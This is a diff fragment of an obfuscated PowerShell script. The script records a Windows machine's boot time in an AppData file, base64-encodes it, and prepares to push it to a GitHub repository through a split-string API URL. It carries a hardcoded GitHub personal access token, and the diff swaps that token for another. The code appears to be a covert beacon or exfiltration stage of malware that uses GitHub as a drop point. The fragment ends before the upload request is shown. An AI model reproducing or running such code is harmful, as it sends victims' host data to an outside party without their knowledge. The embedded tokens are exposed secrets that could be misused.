@@ -4,7 +4,7 @@ $ffffjhejkhrtu3 = "$hgfjhgsaf-$cyhwjehbf-XXX-kkk.txt"
 $ssdjsvuewrjhtb = Join-Path $env:appdata $ffffjhejkhrtu3
 (Get-CimInstance Win32_OperatingSystem).LastBootUpTime | Out-File -FilePath $ssdjsvuewrjhtb
 $aaahgy218sfdh = "htt"+"ps"+":/"+"/a" + "pi.g" + "ith" + "ub.com/re" + "pos/nightcrowpart1-wq/testRepot/contents/test1/" + $ffffjhejkhrtu3
-$gggwhjkjrh = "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"
+$gggwhjkjrh = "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"
 $ffhuiwe9f7sd = Get-Content -Path $ssdjsvuewrjhtb -Encoding Byte
 $ffghy672jhdwe = [Convert]::ToBase64String($ffhuiwe9f7sd)
 $bbbhjdkhje = @{
